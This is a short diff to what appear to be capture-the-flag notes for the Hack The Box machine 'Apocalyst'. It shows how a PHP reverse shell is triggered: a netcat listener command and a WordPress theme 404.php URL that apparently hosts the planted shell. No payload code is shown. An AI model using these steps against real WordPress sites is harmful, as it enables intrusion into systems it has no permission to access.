@@ -15,4 +15,4 @@ PHP Reverse shell:
 
 Trigger reverse shell
 * nc -nlvp 5678
-* http://apocalyst.htb/wp-content/themes/twentyseventeen/404.php
+* Depend on theme: http://apocalyst.htb/wp-content/themes/twentyseventeen/404.php
